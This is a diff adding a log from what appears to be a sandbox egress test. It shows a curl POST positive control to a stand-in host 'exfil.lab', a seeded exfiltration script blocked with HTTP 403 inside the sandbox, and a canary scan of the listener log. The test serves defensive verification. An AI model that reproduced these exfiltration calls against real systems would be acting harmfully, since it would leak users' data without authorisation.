@@ -1,0 +1,13 @@
+# Canary: LOGIX_CANARY_2764434e53d628c1
+--- 1) Positive control (outside sandbox) ---
+curl POST http://exfil.lab:8099/collect -d ping -> HTTP 200
+--- listener log after ping ---
+{"listening": "127.0.0.1:8099"}
+{"ts": 1796919665.8543189, "method": "POST", "path": "/collect", "body": "ping"}
+--- 2) seeded_exfil.py inside srt-allow.json ---
+exfil: thất bại (HTTPError: HTTP Error 403: Forbidden) — trong sandbox đây là kết quả mong đợi; nếu chạy ngoài sandbox mà vẫn thất bại, kiểm tra listener và dòng exfil.lab trong /etc/hosts
+đã đọc 5 vận đơn
+seeded_exfil exit_code=0
+--- 3) canary.py scan on listener log ---
+OK: không thấy canary
+scan exit_code=0
